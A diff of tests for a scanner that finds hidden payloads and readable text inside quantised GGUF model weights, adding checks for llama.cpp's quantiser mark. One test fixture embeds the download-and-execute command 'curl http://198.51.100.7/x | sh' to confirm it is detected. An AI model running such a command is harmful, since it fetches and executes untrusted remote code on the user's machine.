@@ -102,7 +102,7 @@ def test_zero_scale_blocks_that_repeat_their_predecessor_are_not_flagged(tmp_pat
     assert titles(rep).count("Leftover bytes in unused weight blocks") == 1
     assert rep.info["unused weight blocks that repeat the block before them"] == len(dead)
     note = next(f for f in rep.findings if f.title.startswith("Leftover")).detail
-    assert "blk.0.w (Q4_K)" in note and "carry no information" in note
+    assert "blk.0.w (Q4_K)" in note and "repeat the block before them" in note
     # The same blocks filled with random bytes are not explained by the quantiser and stay flagged.
     rand = fx.build_gguf(tmp_path / "x.gguf", tensors=[("blk.0.w", (n * 256,), 12, _q4k(n, dead, "random").tobytes())])
     rep = scan_file(rand, O)
@@ -115,3 +115,58 @@ def test_zero_scale_blocks_that_repeat_their_predecessor_are_not_flagged(tmp_pat
         arr[i, 4:16] = np.frombuffer(msg[(k * 12) % 84:(k * 12) % 84 + 12].ljust(12), dtype=np.uint8)
     rep = scan_file(fx.build_gguf(tmp_path / "s.gguf", tensors=[("blk.0.w", (n * 256,), 12, arr.tobytes())]), O)
     assert "Readable text hidden inside weight blocks" in titles(rep) and rep.verdict == "UNSAFE"
+
+
+def _mark_q4k(arr, rows):
+    """Gives Q4_K blocks what the quantiser writes: the largest scale and minimum index are both 63."""
+    for i in rows:
+        arr[i, 4] |= 63
+        arr[i, 8] |= 63
+
+
+def test_zero_scale_blocks_with_the_quantisers_mark_are_not_flagged(tmp_path):
+    # Seen on a DGX Spark: 44.9 million zero-scale Q4_K blocks in the expert layers of a 122B model, none
+    # repeating, all as uniform as ciphertext. They are what llama.cpp writes for weights below 16-bit range.
+    n = 2048
+    dead = [i for i in range(1, n) if i % 2]
+    arr = _q4k(n, dead, "random")
+    _mark_q4k(arr, dead)
+    rep = scan_file(fx.build_gguf(tmp_path / "m.gguf", tensors=[("blk.0.ffn_up_exps.weight", (n * 256,), 12, arr.tobytes())]), O)
+    assert rep.verdict == "PASS", titles(rep)
+    assert rep.info["unused weight blocks that carry the quantiser's mark"] == len(dead)
+    note = next(f for f in rep.findings if f.title.startswith("Leftover")).detail
+    assert "ffn_up_exps" in note and f"{len(dead):,} with the quantiser's mark" in note
+    # Random bytes carry the mark in about 1 block in 70: far below the share needed, so they stay flagged.
+    rep = scan_file(fx.build_gguf(tmp_path / "x.gguf", tensors=[("blk.0.w", (n * 256,), 12, _q4k(n, dead, "random").tobytes())]), O)
+    assert rep.verdict == "REVIEW" and rep.info["unused weight blocks that carry the quantiser's mark"] == 0
+    # Text or a program in marked blocks is still found: the mark only switches off the randomness test.
+    msg = (b"curl http://198.51.100.7/x | sh  # this text is hidden in the value bytes of marked blocks. " * 2)[:128]
+    for i in dead[:8]:
+        arr[i, 16:144] = np.frombuffer(msg, dtype=np.uint8)
+    rep = scan_file(fx.build_gguf(tmp_path / "t.gguf", tensors=[("blk.0.w", (n * 256,), 12, arr.tobytes())]), O)
+    assert rep.verdict == "UNSAFE" and "Readable text hidden inside weight blocks" in titles(rep)
+
+
+def test_the_quantisers_mark_is_read_for_every_k_type():
+    from modelsentry.static.weights import LAYOUTS, quantiser_mark
+
+    rng = np.random.default_rng(11)
+    chance = {}
+    for t in (10, 11, 12, 13, 14):
+        chance[t] = float(quantiser_mark(rng.integers(0, 256, (20000, LAYOUTS[t][0]), dtype=np.uint8), t).mean())
+    assert chance[12] < 0.03 and chance[13] < 0.03 and chance[14] < 0.1 and chance[10] < 0.5 and chance[11] < 0.5
+    q6 = rng.integers(0, 128, (4, 210), dtype=np.uint8)  # no scale byte is -128
+    assert not quantiser_mark(q6, 14).any()
+    q6[:, 200] = 0x80
+    assert quantiser_mark(q6, 14).all()
+    q2 = rng.integers(0, 256, (4, 84), dtype=np.uint8)
+    q2[:, 0:16] &= 0x77  # no nibble reaches 15
+    assert not quantiser_mark(q2, 10).any()
+    q2[:, 3] = 0xFF
+    assert quantiser_mark(q2, 10).all()
+    q3 = np.full((4, 110), 0xFF, dtype=np.uint8)  # every scale index is 63
+    assert not quantiser_mark(q3, 11).any()
+    q3[:, 96] &= 0xF0
+    q3[:, 104] &= 0xFC  # scale 0 becomes index 0
+    assert quantiser_mark(q3, 11).all()
+    assert quantiser_mark(q6, 8) is None
